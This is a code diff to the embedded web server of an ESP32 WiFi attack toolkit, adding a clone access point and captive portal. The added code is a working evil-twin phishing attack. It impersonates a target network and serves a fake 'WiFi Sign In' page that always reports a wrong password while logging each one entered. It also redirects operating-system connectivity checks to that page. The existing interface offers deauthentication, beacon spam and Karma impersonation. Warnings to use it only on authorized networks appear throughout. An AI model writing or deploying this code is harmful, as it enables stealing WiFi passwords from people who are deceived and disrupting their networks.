@@ -18,12 +18,37 @@
 #include "pcap.h"
 #include "karma.h"
 #include "ble_mgr.h"
+#include "clone_ap.h"
 
 static const char *TAG = "web";
 static httpd_handle_t s_server;
 
 
 
+
+static const char *PORTAL_HTML =
+"<!doctype html><html><head><meta charset='utf-8'><meta name='viewport' content='width=device-width,initial-scale=1'>"
+"<title>WiFi Sign In</title><style>"
+"body{margin:0;font-family:system-ui,-apple-system,Arial;background:#f3f5f7;color:#1f2937}"
+".wrap{max-width:420px;margin:0 auto;padding:24px}"
+".card{background:#fff;border-radius:16px;padding:24px;box-shadow:0 10px 30px rgba(0,0,0,.08);margin-top:10vh}"
+"h1{margin:0 0 6px 0;font-size:24px}.muted{color:#6b7280;font-size:14px;line-height:1.4}"
+"label{display:block;margin:16px 0 6px 0;font-size:13px;color:#374151}"
+"input{width:100%;padding:12px 14px;border:1px solid #d1d5db;border-radius:10px;font-size:15px;box-sizing:border-box}"
+"button{width:100%;margin-top:16px;padding:12px 14px;border:0;border-radius:10px;background:#2563eb;color:#fff;font-size:15px;font-weight:700;cursor:pointer}"
+".small{margin-top:14px;font-size:12px;color:#6b7280}.err{color:#b91c1c;margin-top:10px;font-size:13px;display:none}"
+"</style></head><body><div class='wrap'><div class='card'>"
+"<h1 id='t'>WiFi Sign In</h1><div class='muted' id='d'>Enter the WiFi password to continue.</div>"
+"<label for='p'>Password</label><input id='p' type='password' placeholder='WiFi password' autocomplete='off'>"
+"<button onclick='send()'>Connect</button>"
+"<div class='err' id='e'>Incorrect password. Please try again.</div>"
+"<div class='small'>Authorized network test portal.</div>"
+"</div></div><script>"
+"async function send(){const p=document.getElementById('p').value; if(!p){document.getElementById('e').style.display='block';return;}"
+"try{await fetch('/api/clone_submit',{method:'POST',headers:{'Content-Type':'application/x-www-form-urlencoded'},body:'pass='+encodeURIComponent(p)});}catch(e){}"
+"document.getElementById('e').style.display='block'; document.getElementById('p').value=''; document.getElementById('p').focus();"
+"setTimeout(()=>{document.getElementById('e').textContent='Could not verify password. Please try again.';},800);}"
+"</script></body></html>";
 static const char *INDEX_HTML =
 "<!doctype html><html><head><meta charset='utf-8'><meta name='viewport' content='width=device-width,initial-scale=1'>"
 "<title>espghost-plus</title><style>"
@@ -54,7 +79,7 @@ static const char *INDEX_HTML =
 ".stack{display:flex;flex-direction:column;gap:14px}"
 ".tabs{display:flex;gap:8px;margin:8px 0 14px 0}.tab{padding:10px 16px;border-radius:12px;border:1px solid var(--line);background:#0f1520;color:var(--muted);cursor:pointer;font-weight:700}.tab.active{background:linear-gradient(135deg,var(--acc),#5b7cfa);color:white;border-color:transparent}"
 "</style></head><body><div class='wrap'>"
-"<div class='hdr'><div class='brand'><div class='logo'>G+</div><div><h1>espghost-plus <span class='sub'>v0.9.0</span></h1><div class='sub'>ESP32-C3 WiFi security toolkit &bull; for authorized testing only</div></div></div>"
+"<div class='hdr'><div class='brand'><div class='logo'>G+</div><div><h1>espghost-plus <span class='sub'>v0.10.0</span></h1><div class='sub'>ESP32-C3 WiFi security toolkit &bull; for authorized testing only</div></div></div>"
 "<div class='pill' id='conn'>connecting...</div></div>"
 "<div class='banner'>Use only on networks/devices you own or have explicit written permission to test. Active actions (deauth/disassoc/beacon/probe) can disrupt networks.</div>"
 
@@ -116,6 +141,12 @@ static const char *INDEX_HTML =
 "<div class='muted small' style='margin-top:4px'>Beacon/probe: leave empty for random names, or set a custom SSID. 'Randomize' appends random suffix.</div></div>"
 "<div class='row' style='margin-top:10px'><button class='danger' onclick='doActive()'>Start active</button><button onclick=\"act('/api/active_stop','POST','Active stop requested')\">Stop active</button></div>"
 "<div class='muted small' style='margin-top:6px'>Deauth/disassoc use the selected target BSSID. Beacon/probe spam broadcast on chosen channel.</div></div>"
+
+"<div class='card'><h3><span class='dot'></span>Clone AP / Captive Portal (authorized only)</h3>"
+"<div class='muted small'>Clones SSID as an open AP with a captive portal. When a client connects and enters a password in the portal, it is logged to Activity Log (<span class='mono'>CLONE_AP_PASS</span>). Note: this logs portal-submitted passwords (not WPA2 handshake passphrases). Starting changes the device AP SSID/channel &mdash; you may need to reconnect to the new SSID and open <span class='mono'>http://192.168.4.1/admin</span>.</div>"
+"<div class='row' style='margin-top:8px'><label>SSID</label><input id='cloneSsid' placeholder='(use selected target SSID)' style='min-width:180px'><label>Ch</label><input id='cloneCh' value='1' size='3'>"
+"<button class='danger' onclick='doCloneStart()'>Start clone AP</button><button onclick=\"act('/api/clone_stop','POST','Clone AP stop')\">Stop / restore</button><button onclick='loadClone()'>Status</button></div>"
+"<pre id='cloneStatus' class='mono muted'>Not running.</pre></div>"
 
 "<div class='card'><h3><span class='dot'></span>Karma / Probe Responder (authorized only)</h3>"
 "<div class='muted small'>Listens for probe requests from nearby devices and responds with matching beacon/probe-response frames (SSID impersonation). Useful for testing client probe behavior. Use only in authorized lab environments.</div>"
@@ -227,12 +258,34 @@ static const char *INDEX_HTML =
 "async function loadPins(){if(!needSel())return; try{const j=JSON.parse(await api('/api/wps_pins?bssid='+encodeURIComponent(sel.bssid))); let out='Target: '+j.bssid+'\\nComputePIN (Zhao): '+j.compute_pin+'\\n\\nDerived:\\n'+(j.derived_pins||[]).join('\\n')+'\\n\\nCommon/default PINs:\\n'+(j.common_pins||[]).join('\\n'); out+='\\n\\nNote: test on your own equipment with reaver/bully/pixiewps as appropriate.'; $('pins').textContent=out; $('pins').classList.remove('muted');}catch(e){$('pins').textContent='pin err '+e;}}"
 "async function doKarmaStart(){const ch=v('kch')||1; const dur=v('kdur')||120; if(!confirm(`AUTHORIZED USE ONLY.\\n\\nStart Karma responder on ch ${ch} for ${dur}s?`)) return; await act(`/api/karma_start?ch=${encodeURIComponent(ch)}&dur=${encodeURIComponent(dur)}`,'POST','Karma start'); setTimeout(loadKarma,1500);}"
 "async function loadKarma(){try{const j=JSON.parse(await api('/api/karma_status')); let out='Probed SSIDs: '+j.count+' | frames sent: '+j.sent+'\\n\\n'; out += (j.ssids&&j.ssids.length)?j.ssids.map((s,i)=>`${i+1}. ${s}`).join('\\n'):'(none yet)'; $('karma').textContent=out; $('karma').classList.remove('muted');}catch(e){$('karma').textContent='karma err '+e;}}"
-"refresh(); loadFiles(); loadLog(); toggleActiveOpts(); setInterval(()=>{refresh(); loadLog(); if(currentTab==='ble'){loadBle(); loadGatt(); loadSpam();}},5000);"
+"async function doCloneStart(){const ssid=v('cloneSsid')||(sel?(sel.ssid||''):''); const ch=v('cloneCh')||(sel?(sel.ch||1):1); if(!ssid){ui('Enter SSID or select a target','err'); return;} if(!confirm(`AUTHORIZED USE ONLY.\\n\\nStart clone AP/captive portal?\\nSSID: ${ssid}\\nChannel: ${ch}\\n\\nDevice AP will change. Reconnect to \"${ssid}\" and open http://192.168.4.1/admin for admin UI.`)) return; await act(`/api/clone_start?ssid=${encodeURIComponent(ssid)}&ch=${encodeURIComponent(ch)}`,'POST','Clone AP start'); setTimeout(loadClone,1000);}"
+"async function loadClone(){try{const j=JSON.parse(await api('/api/clone_status')); let out='Running: '+j.running+'\\nSSID: '+(j.ssid||'-')+'\\nChannel: '+(j.channel||'-')+'\\nSubmissions: '+(j.submits||0)+'\\nLast IP: '+(j.last_ip||'-')+'\\nLast password: '+(j.last_pass||'-'); if(j.running) out += '\\n\\nAdmin URL: http://192.168.4.1/admin (after connecting to cloned SSID)'; $('cloneStatus').textContent=out; $('cloneStatus').classList.remove('muted');}catch(e){$('cloneStatus').textContent='clone status err '+e;}}"
+"refresh(); loadFiles(); loadLog(); toggleActiveOpts(); loadClone(); setInterval(()=>{refresh(); loadLog(); loadClone(); if(currentTab==='ble'){loadBle(); loadGatt(); loadSpam();}},5000);"
 "</script></body></html>";
 
 static esp_err_t root_get(httpd_req_t *req) {
+    if (clone_ap_is_running()) {
+        httpd_resp_set_type(req, "text/html");
+        return httpd_resp_send(req, PORTAL_HTML, HTTPD_RESP_USE_STRLEN);
+    }
     httpd_resp_set_type(req, "text/html");
     return httpd_resp_send(req, INDEX_HTML, HTTPD_RESP_USE_STRLEN);
+}
+static esp_err_t admin_get(httpd_req_t *req) {
+    httpd_resp_set_type(req, "text/html");
+    return httpd_resp_send(req, INDEX_HTML, HTTPD_RESP_USE_STRLEN);
+}
+static esp_err_t portal_get(httpd_req_t *req) {
+    httpd_resp_set_type(req, "text/html");
+    return httpd_resp_send(req, PORTAL_HTML, HTTPD_RESP_USE_STRLEN);
+}
+static esp_err_t captive_redirect(httpd_req_t *req) {
+    if (clone_ap_is_running()) {
+        httpd_resp_set_status(req, "302 Found");
+        httpd_resp_set_hdr(req, "Location", "http://192.168.4.1/");
+        return httpd_resp_send(req, "redirect", HTTPD_RESP_USE_STRLEN);
+    }
+    return root_get(req);
 }
 
 static const char *method_name(int m){
@@ -241,6 +294,12 @@ static const char *method_name(int m){
 static esp_err_t not_found_handler(httpd_req_t *req, httpd_err_code_t err)
 {
     (void)err;
+    if (clone_ap_is_running()) {
+        /* Captive portal catch-all: redirect unknown paths to portal */
+        httpd_resp_set_status(req, "302 Found");
+        httpd_resp_set_hdr(req, "Location", "http://192.168.4.1/");
+        return httpd_resp_send(req, "redirect", HTTPD_RESP_USE_STRLEN);
+    }
     app_log("web: 404 %s %s", method_name(req->method), req->uri);
     char msg[128];
     snprintf(msg, sizeof(msg), "No handler for %.8s %.96s", method_name(req->method), req->uri);
@@ -657,6 +716,72 @@ static esp_err_t ble_spam_status_get(httpd_req_t *req){
     httpd_resp_set_type(req,"application/json"); httpd_resp_sendstr(req,out); free(out); cJSON_Delete(o); return ESP_OK;
 }
 
+static void url_decode_inplace(char *s){
+    char tmp[256]; url_decode(tmp, s, sizeof(tmp)); strncpy(s, tmp, 255); s[255]=0;
+}
+static esp_err_t clone_start_post(httpd_req_t *req){
+    char ssid[64]=""; char chs[8]="1";
+    qget(req,"ssid",ssid,sizeof(ssid));
+    qget(req,"ch",chs,sizeof(chs));
+    if(!ssid[0]) {
+        /* default to selected target ssid */
+        app_state_t *st = app_state_get();
+        if (st->has_target && st->target_ssid[0]) strncpy(ssid, st->target_ssid, sizeof(ssid)-1);
+    }
+    if(!ssid[0]) return httpd_resp_send_err(req,400,"ssid required");
+    int ch = atoi(chs); if(ch<1||ch>13) ch=1;
+    app_log("web: clone AP start ssid='%s' ch=%d", ssid, ch);
+    esp_err_t err = clone_ap_start(ssid, (uint8_t)ch);
+    if(err!=ESP_OK) return httpd_resp_sendstr(req,"err");
+    return httpd_resp_sendstr(req,"ok");
+}
+static esp_err_t clone_stop_post(httpd_req_t *req){
+    app_log("web: clone AP stop");
+    clone_ap_stop();
+    return httpd_resp_sendstr(req,"ok");
+}
+static esp_err_t clone_status_get(httpd_req_t *req){
+    clone_ap_status_t st; clone_ap_get_status(&st);
+    cJSON *o=cJSON_CreateObject();
+    cJSON_AddBoolToObject(o,"running", st.running);
+    cJSON_AddStringToObject(o,"ssid", st.ssid);
+    cJSON_AddNumberToObject(o,"channel", st.channel);
+    cJSON_AddStringToObject(o,"last_ip", st.last_ip);
+    cJSON_AddStringToObject(o,"last_pass", st.last_pass);
+    cJSON_AddNumberToObject(o,"submits", st.submits);
+    char *out=cJSON_PrintUnformatted(o);
+    httpd_resp_set_type(req,"application/json"); httpd_resp_sendstr(req,out); free(out); cJSON_Delete(o); return ESP_OK;
+}
+static esp_err_t clone_submit_post(httpd_req_t *req){
+    char buf[256] = {0};
+    int total = req->content_len;
+    if (total <= 0 || total >= (int)sizeof(buf)) total = (int)sizeof(buf)-1;
+    int r = httpd_req_recv(req, buf, total);
+    if (r <= 0) return httpd_resp_send_err(req,400,"no body");
+    buf[r] = 0;
+    char pass[128] = {0};
+    /* try urlencoded body: pass=... */
+    char *p = strstr(buf, "pass=");
+    if (p) {
+        p += 5;
+        char tmp[128] = {0};
+        size_t i=0; while(p[i] && p[i] != '&' && i+1 < sizeof(tmp)) { tmp[i]=p[i]; i++; }
+        tmp[i]=0;
+        url_decode(pass, tmp, sizeof(pass));
+    } else {
+        url_decode(pass, buf, sizeof(pass));
+    }
+    char ipstr[20] = "-";
+    int fd = httpd_req_to_sockfd(req);
+    struct sockaddr_in addr; socklen_t alen = sizeof(addr);
+    if (fd >= 0 && getpeername(fd, (struct sockaddr*)&addr, &alen) == 0) {
+        inet_ntoa_r(addr.sin_addr, ipstr, sizeof(ipstr));
+    }
+    clone_ap_record_submit(ipstr, pass);
+    httpd_resp_set_type(req, "application/json");
+    return httpd_resp_sendstr(req, "{\"ok\":true}");
+}
+
 static esp_err_t log_get(httpd_req_t *req){
     char *buf = calloc(1, 4096);
     if (!buf) return httpd_resp_send_err(req,500,"oom");
@@ -762,6 +887,19 @@ static httpd_uri_t routes[] = {
     { .uri="/api/ble_spam_stop", .method=HTTP_POST, .handler=ble_spam_stop_post },
     { .uri="/api/ble_spam_stop", .method=HTTP_GET, .handler=ble_spam_stop_post },
     { .uri="/api/ble_spam_status", .method=HTTP_GET, .handler=ble_spam_status_get },
+    { .uri="/api/clone_start", .method=HTTP_POST, .handler=clone_start_post },
+    { .uri="/api/clone_start", .method=HTTP_GET, .handler=clone_start_post },
+    { .uri="/api/clone_stop", .method=HTTP_POST, .handler=clone_stop_post },
+    { .uri="/api/clone_stop", .method=HTTP_GET, .handler=clone_stop_post },
+    { .uri="/api/clone_status", .method=HTTP_GET, .handler=clone_status_get },
+    { .uri="/api/clone_submit", .method=HTTP_POST, .handler=clone_submit_post },
+    { .uri="/admin", .method=HTTP_GET, .handler=admin_get },
+    { .uri="/portal", .method=HTTP_GET, .handler=portal_get },
+    { .uri="/generate_204", .method=HTTP_GET, .handler=captive_redirect },
+    { .uri="/hotspot-detect.html", .method=HTTP_GET, .handler=captive_redirect },
+    { .uri="/connecttest.txt", .method=HTTP_GET, .handler=captive_redirect },
+    { .uri="/redirect", .method=HTTP_GET, .handler=captive_redirect },
+    { .uri="/ncsi.txt", .method=HTTP_GET, .handler=captive_redirect },
     { .uri="/api/log", .method=HTTP_GET, .handler=log_get },
     { .uri="/api/storage", .method=HTTP_GET, .handler=storage_get },
     { .uri="/api/storage/clear", .method=HTTP_POST, .handler=storage_clear_post },
